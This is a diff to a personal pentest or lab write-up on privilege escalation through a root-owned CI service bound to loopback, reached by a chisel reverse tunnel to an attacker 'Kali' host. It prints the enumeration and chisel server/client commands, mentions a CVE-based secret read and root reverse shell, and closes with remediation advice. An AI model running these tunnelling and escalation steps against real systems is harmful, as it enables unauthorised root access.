@@ -1,40 +1,42 @@
-# Privilege Escalation — Internal-Service Pivot (Tunnelling)
+# Internal-Service Pivot (Tunnelling)
 
-Observed on 1 host, and an important pattern: the escalation path was a service that was
-**only listening on `127.0.0.1`** and therefore invisible to the perimeter scan and to
-`sudo -l`. It had to be surfaced by local enumeration, then reached through a tunnel.
+The escalation path was a service listening **only on `127.0.0.1`** — invisible to the
+external scan and to `sudo -l`. I had to surface it locally, then tunnel to it. 1 box, but
+an important reflex.
 
-## Pattern exploited
-
-1. A lateral user had no sudo rights — `sudo -l` yielded nothing.
-2. Process/port enumeration (and `pspy`) revealed a root-owned CI server bound to
-   `127.0.0.1:8080`.
-3. A tunnel (Chisel) forwarded the internal port back to the attacker.
-4. A known CVE in the CI server was used to read its initial admin secret, and its script
-   console executed a reverse shell as root.
+## Surface it
 
 ```bash
-ss -tlnp                 # find services bound only to loopback
-./chisel client ATTACKER:PORT R:LOCAL:127.0.0.1:8080   # forward internal service out
+ss -tlnp            # services bound to 127.0.0.1 only
+# (pspy also catches root-owned local services)
 ```
 
-## Lesson learned
+When `sudo -l` is empty for a lateral user, this is where I go next — a root-owned service
+on loopback is a common, high-impact miss.
 
-When `sudo -l` is empty for a lateral user, pivot to **process and loopback-port
-enumeration**. Root-owned services bound to localhost are a common, high-impact escalation
-that nothing on the network perimeter will show you.
+## Tunnel out with chisel
 
-## Root cause
+[chisel](https://github.com/jpillora/chisel) — server on Kali, client on the target,
+reverse port-forward the internal port back to me:
 
-A privileged internal service, assumed safe because it only listens on loopback, reachable
-once any local foothold exists — "internal = trusted" is not a security boundary on a
-multi-user host.
+```bash
+# Kali:
+./chisel server -p 9001 --reverse
+# Target:
+./chisel client KALI:9001 R:8080:127.0.0.1:8080
+# now hit http://127.0.0.1:8080 from Kali and exploit it locally (it runs as root)
+```
 
-## Defensive remediation
+On the box I hit, the internal service was a CI server — I read its admin secret via a CVE
+and ran a script-console reverse shell as root.
 
-- **Patch and harden internal services** to the same standard as external ones — loopback
-  is not a trust boundary against a local attacker.
-- **Authenticate and least-privilege** internal admin consoles; don't run them as root.
-- **Restrict local egress** and outbound connections to limit tunnelling; monitor for
-  unexpected outbound sessions and tunnelling tools.
-- Segment and monitor east-west/local traffic, not just the perimeter.
+## Root cause & fix
+
+A privileged internal service assumed safe because it's loopback-only — but loopback isn't
+a trust boundary once any local foothold exists.
+
+**Fix (blue team):** harden and patch internal services like external ones; authenticate
+them; don't run them as root; restrict local egress and monitor for tunnelling tools and
+unexpected outbound sessions.
+
+*— boaz*
